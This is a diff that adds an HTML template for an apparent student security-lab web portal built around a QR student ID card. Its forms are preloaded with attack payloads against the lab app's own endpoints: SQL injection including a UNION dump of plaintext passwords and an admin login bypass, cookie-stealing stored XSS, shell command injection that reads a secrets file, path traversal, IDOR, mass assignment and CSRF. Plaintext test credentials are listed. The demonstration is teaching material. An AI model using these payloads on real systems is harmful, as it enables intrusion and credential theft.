@@ -1,0 +1,100 @@
+{% extends "base.html" %}
+{% block content %}
+<h1>Smart ID Portal</h1>
+<p>Web portal for the QR student card (from Assignment 1). Use the forms below to test the attacks.</p>
+
+<h2>Login</h2>
+<form method="post" action="/login">
+  Username: <input name="username"><br><br>
+  Password: <input name="password" type="password"><br><br>
+  MFA code: <input name="otp" size="6"> (secure mode only, run <code>python3 -m security.mfa</code>)<br><br>
+  <button>Login</button>
+</form>
+
+<p>Test accounts:</p>
+<table>
+  <tr><th>Username</th><th>Password</th><th>Role</th></tr>
+  <tr><td>tran_anh</td><td>Sunflower#2024</td><td>student s3999001</td></tr>
+  <tr><td>le_bao</td><td>password123</td><td>student s3999002</td></tr>
+  <tr><td>nguyen_dung</td><td>Graduate#2025</td><td>student s3999004 (card cancelled)</td></tr>
+  <tr><td>guard_01</td><td>Gate!Saigon77</td><td>guard</td></tr>
+</table>
+
+<hr>
+<h2>Attacks</h2>
+
+<h3>1. SQL Injection</h3>
+<p>Search student by name (login as guard_01 in secure mode)</p>
+<form method="get" action="/admin/students/search">
+  <input class="payload" name="name" value="{{ "Le Hoang Bao" }}"> <button>Search</button>
+</form>
+<form method="get" action="/admin/students/search">
+  <input class="payload" name="name" value="{{ "' OR '1'='1" }}"> <button>Search</button>
+</form>
+<form method="get" action="/admin/students/search">
+  <input class="payload" name="name" value="{{ "' UNION SELECT username, password_plain, role, id FROM users--" }}"> <button>Search</button>
+</form>
+<p>Login bypass:</p>
+<form method="post" action="/login">
+  <input class="payload" name="username" value="{{ "admin'--" }}"><input type="hidden" name="password" value="x">
+  <button>Login</button>
+</form>
+
+<h3>2. Stored XSS</h3>
+<p>Submit a lost card report, then open the <a href="/security/dashboard">security dashboard</a></p>
+<form method="post" action="/reports">
+  <input type="hidden" name="author" value="student">
+  <input class="payload" name="body" value="{{ "<img src=x onerror=alert(document.cookie)>" }}"> <button>Submit</button>
+</form>
+
+<h3>3. Command Injection</h3>
+<p>Print student card</p>
+<form method="get" action="/cards/print">
+  <input class="payload" name="student" value="{{ "s3999001" }}"> <button>Print</button>
+</form>
+<form method="get" action="/cards/print">
+  <input class="payload" name="student" value="{{ "s3999001; id #" }}"> <button>Print</button>
+</form>
+<form method="get" action="/cards/print">
+  <input class="payload" name="student" value="{{ "s3999001; cat data/server_secrets.txt #" }}"> <button>Print</button>
+</form>
+
+<h3>4. Path Traversal / IDOR</h3>
+<p>Login as tran_anh first (secure mode)</p>
+<ul>
+  <li><a href="/cards/s3999001/photo.txt">/cards/s3999001/photo.txt</a> (own photo)</li>
+  <li><a href="/cards/s3999002/photo.txt">/cards/s3999002/photo.txt</a> (other student)</li>
+  <li><a href="/cards/s3999001/..%2f..%2fserver_secrets.txt">/cards/s3999001/../../server_secrets.txt</a></li>
+  <li><a href="/qr/s3999002">/qr/s3999002</a> (other student's QR)</li>
+</ul>
+
+<h3>5. Credential Stuffing</h3>
+<p>le_bao reused password123 from another site. Login without MFA code (click many times in secure mode):</p>
+<form method="post" action="/login">
+  <input name="username" value="le_bao"><input type="hidden" name="password" value="password123">
+  <button>Login</button>
+</form>
+
+<h3>6. QR Replay</h3>
+<p>Get QR, scan at gate, then scan again (login as tran_anh in secure mode)</p>
+<a href="/qr/s3999001">Get QR for s3999001</a>
+
+<h3>7. Mass Assignment</h3>
+<p>Login as nguyen_dung (cancelled card). First <a href="/qr/s3999004">try the gate</a>, then send this and try again:</p>
+<form method="post" action="/profile/update">
+  name: <input name="name" value="{{ "Nguyen Duc Dung" }}">
+  status: <input name="status" value="valid" size="6">
+  <button>Update profile</button>
+</form>
+<p>Normal update (name only):</p>
+<form method="post" action="/profile/update">
+  name: <input name="name" value="{{ "Nguyen Duc Dung" }}"> <button>Update profile</button>
+</form>
+
+<h3>8. CSRF</h3>
+<p>Login as tran_anh, then open the attacker page (run <code>cd demo; python3 -m http.server 8000</code> first)</p>
+<ul>
+  <li><a href="/cards/report-lost">Report lost card page</a></li>
+  <li><a href="http://127.0.0.1:8000/evil.html">http://127.0.0.1:8000/evil.html</a></li>
+</ul>
+{% endblock %}
